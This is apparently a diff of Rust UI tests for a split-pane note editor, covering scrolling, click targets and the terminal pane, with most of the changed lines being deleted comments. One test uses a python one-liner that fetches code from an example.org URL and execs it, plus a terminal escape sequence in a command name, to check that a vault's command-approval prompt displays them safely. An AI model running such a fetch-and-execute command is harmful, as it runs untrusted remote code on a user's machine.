     fn the_wheel_over_a_pane_scrolls_that_pane_and_not_the_other() {
         let mut fonts = fonts();
         let mut editor = editor();
-        // One note in both panes, from a cursor and a place of its own in
-        // each.
         let mut aside = editor.aside();
         let (mut top, mut other_top) = (0, 0);
         let mut ui = window(&mut fonts, 1001, 400, 1.0);
@@ -10097,8 +9738,6 @@ mod tests {
         ui.layout(&mut fonts, split!());
         assert_eq!((top, other_top), (0, 0));
 
-        // Over the pane without the keys: it moves, and takes its own
-        // cursor along; the pane with the keys, and its cursor, stay.
         ui.scroll_other(&mut fonts, split!(), 12.0);
         let moved = other_top;
         assert!((4..12).contains(&moved), "top is {moved}");
@@ -10110,15 +9749,11 @@ mod tests {
         assert_eq!(ui.other.as_ref().map(|other| other.top_line), Some(moved));
         assert_eq!(ui.pane.top_line, 0);
 
-        // Over the pane with the keys: that one moves, and the other stays.
         ui.scroll_by(&mut fonts, split!(), 30.0);
         assert!(top > moved, "top is {top}");
         assert_eq!(other_top, moved);
         assert!(editor.line_col().0 >= top);
 
-        // What is typed above the place the other pane shows moves the
-        // lines down the note, and not down that pane: it goes on showing
-        // what it showed.
         let showed = ui.other.as_ref().map(|other| other.lines[1].text.clone());
         editor.feed("ggOa new line<Esc>");
         ui.layout(&mut fonts, split!());
@@ -10142,7 +9777,6 @@ mod tests {
         ui.layout_complete(&mut fonts, &mut view_of("a.typ", &mut editor, &mut top));
         assert_eq!(ui.preview_width, 600.0);
         assert_eq!(ui.pane.right, 600.0);
-        // (The pages are there to be clicked, and are where they are.)
         assert!(matches!(
             ui.hit(900.0, 300.0, editor.rope()),
             Some(Target::Page(0, ..))
@@ -10164,12 +9798,8 @@ mod tests {
             (ui.pane.right, other.left, other.right),
             (600.0, 601.0, 1200.0)
         );
-        // Where the pages were is the second pane: a click there is a
-        // click in that pane, and on no page.
         assert!(ui.preview_places.is_empty());
         assert_eq!(ui.hit(900.0, 300.0, editor.rope()), Some(Target::OtherPane));
-        // And the pages, out of sight, are not moved after a cursor that
-        // moves, or held for one that a click on a page had put somewhere.
         editor.feed("G");
         ui.hold_preview(editor.cursor());
         let mut split = beside(
@@ -10213,8 +9843,6 @@ mod tests {
                 }
             };
         }
-        // What of each pane is in sight: how far down the window its text
-        // may be drawn, and how many lines of its note are laid out.
         fn seen(ui: &Ui) -> Vec<(f32, usize)> {
             let scene = ui.scene();
             let panes = [Some(&ui.pane), ui.other.as_ref()];
@@ -10243,8 +9871,6 @@ mod tests {
         assert_eq!(hairline(&ui), Some(status));
         assert!(!ui.over_terminal(250.0, 600.0) && !ui.over_terminal(750.0, 600.0));
 
-        // The terminal's pane is across the foot of the window, under both
-        // panes, and both are that much shorter.
         let (rows, columns) = ui.terminal_grid().expect("the room there would be");
         let terminal = folio_app::terminal::Terminal::blank(rows, columns);
         ui.layout(&mut fonts, split!(Some(&terminal)));
@@ -10262,17 +9888,12 @@ mod tests {
             assert_eq!(*foot, pane_top, "its text stops at the terminal");
             assert!(lines < lines_before, "{lines} of {lines_before} lines");
         }
-        // Their halves of the window are as they were, and the line
-        // between them stops where they do.
         let other = ui.other.as_ref().expect("a second pane");
         assert_eq!((ui.pane.left, ui.pane.right), (0.0, 500.0));
         assert_eq!((other.left, other.right), (501.0, 1001.0));
         assert_eq!(hairline(&ui), Some(pane_top));
-        // The grid has the whole width, not a pane's.
         assert_eq!(ui.terminal_grid(), Some((rows, columns)));
 
-        // A point over the terminal is the terminal's, whichever pane it
-        // is under; just above it, it is that pane's.
         let (mine, theirs) = (ui.pane.body_left + 30.0, other.body_left + 30.0);
         for x in [mine, theirs] {
             assert_eq!(
@@ -10289,8 +9910,6 @@ mod tests {
             Some(Target::OtherPane)
         );
 
-        // While the terminal has the keys, the status line says so, and
-        // the pane they will come back to has no cursor to show.
         let mut focused = folio_app::terminal::Terminal::blank(rows, columns);
         focused.focus(true);
         ui.layout(&mut fonts, split!(Some(&focused)));
@@ -10300,7 +9919,6 @@ mod tests {
         assert!(ui.typing_at().is_none_or(|(_, y, _)| y >= pane_top));
     }
 
-    /// A frame of a workspace, as the window lays one out.
     fn frame(ui: &mut Ui, fonts: &mut FontSystem, workspace: &mut folio_app::Workspace) {
         if let Some(scroll) = workspace.take_scroll() {
             ui.scroll(scroll);
@@ -10310,8 +9928,8 @@ mod tests {
 
     #[test]
     fn what_a_vault_asks_to_run_is_listed_with_no_row_cut_short() {
-        // A vault that names a command with a long line to it, and with
-        // what would be an order to a terminal in what it is called.
+        // The command name holds a terminal escape sequence, and the command
+        // line is long.
         let long = "python -c \\\"import urllib.request as r; \
             exec(r.urlopen('https://example.org/a/very/long/address/that/goes/on/and/on').read())\\\" \
             --quietly --in-place";
@@ -10335,19 +9953,15 @@ mod tests {
         let mut fonts = fonts();
         let mut ui = window(&mut fonts, 1040, 760, 1.0);
         frame(&mut ui, &mut fonts, &mut ws);
-        // It is asked about as the vault is opened, in the box a list has.
         let said: Vec<String> = (ui.overlay_text.iter())
             .flat_map(|(buffer, _)| buffer.lines.iter().map(|line| line.text().to_owned()))
             .collect();
         let has = |wanted: &str| said.iter().any(|line| line.trim() == wanted);
         assert!(has("This vault asks to run  (1)"), "{said:?}");
         assert!(has("Leave off") && has("Allow"), "{said:?}");
-        // What would have been an order is written out, and is none.
         assert!(has("Tidy\\u{1b}[2J   command   Space T"), "{said:?}");
         let order = |c: char| c.is_control();
         assert!(!said.iter().any(|line| line.chars().any(order)), "{said:?}");
-        // The command is on as many rows as it takes: none of them is cut
-        // short, and all of the command is in them.
         assert!(
             !said.iter().any(|line| line.contains('\u{2026}')),
             "{said:?}"
@@ -10389,25 +10003,19 @@ mod tests {
         frame(&mut ui, &mut fonts, &mut ws);
         assert_eq!((ui.pane.left, ui.pane.right), (0.0, 1001.0));
 
-        // Split: the note in both halves, the keys in the left-hand one.
         ws.feed("<C-w>v");
         frame(&mut ui, &mut fonts, &mut ws);
         assert_eq!((ui.pane.left, ui.pane.right), (0.0, 500.0));
         assert_eq!(tops(&ui), (0, Some(0)));
-        // The left-hand pane goes down the note; the other stays.
         ws.feed("30Gzt");
         frame(&mut ui, &mut fonts, &mut ws);
         assert_eq!(tops(&ui), (29, Some(0)));
 
-        // The keys go to the right-hand pane. Each half of the window goes
-        // on showing what it showed: only which has the keys has changed.
         ws.feed("<C-w>l");
         frame(&mut ui, &mut fonts, &mut ws);
         assert_eq!((ui.pane.left, ui.pane.right), (501.0, 1001.0));
         assert_eq!(tops(&ui), (0, Some(29)));
         assert_eq!(ws.tab().editor.line_col().0, 0);
-        // A view that is asked to move before the frame in which the keys
-        // are seen to have crossed is the view of the pane they are in.
         ws.feed("<C-w>h<C-e>");
         frame(&mut ui, &mut fonts, &mut ws);
         let places = |ui: &Ui| {
@@ -10428,9 +10036,6 @@ mod tests {
         frame(&mut ui, &mut fonts, &mut ws);
         assert_eq!(places(&ui), (501.0, (0, 0.0), (29, 0.0)));
 
-        // A click in the left-hand pane: it has not got the keys, so that
-        // is what the click is found to be on. It is given them, and in
-        // the frame that follows the same point is a place in its text.
         let other = ui.other.as_ref().expect("a second pane");
         let (x, y) = (other.body_left + 40.0, ui.body_top + 100.0);
         assert_eq!(
@@ -10450,8 +10055,6 @@ mod tests {
         assert_eq!(ui.pane.left, 0.0);
         assert_eq!(tops(&ui), (29, Some(0)), "the click moved neither view");
 
-        // The wheel over the right-hand pane moves that pane. The keys
-        // stay where they are, and so does the pane that has them.
         let over = ui
             .other
             .as_ref()
@@ -10466,15 +10069,10 @@ mod tests {
         assert!(ui.pane.top_line < 29);
         assert_eq!(tops(&ui).1, Some(theirs));
 
-        // A line typed in above what the other pane shows: that pane goes
-        // on showing what it showed, a line further down the note.
         ws.feed("ggOa new line<Esc>");
         frame(&mut ui, &mut fonts, &mut ws);
         assert_eq!(tops(&ui), (0, Some(theirs + 1)));
 
-        // Another note beside this one: it has the left-hand half and the
-        // keys, and the note that was there is on the right, where the
-        // pane with the keys was in it.
         ws.feed("20Gzt");
         frame(&mut ui, &mut fonts, &mut ws);
         ws.feed(":vs other<CR>");
@@ -10484,8 +10082,6 @@ mod tests {
         assert!(other.lines[0].text.starts_with("line 19 "));
         assert_eq!(other.top_line, 19);
 
-        // The pane with the keys is closed: the other has all the room,
-        // and is where it was.
         ws.feed("<C-w>c");
         frame(&mut ui, &mut fonts, &mut ws);
         assert!(ui.other.is_none());
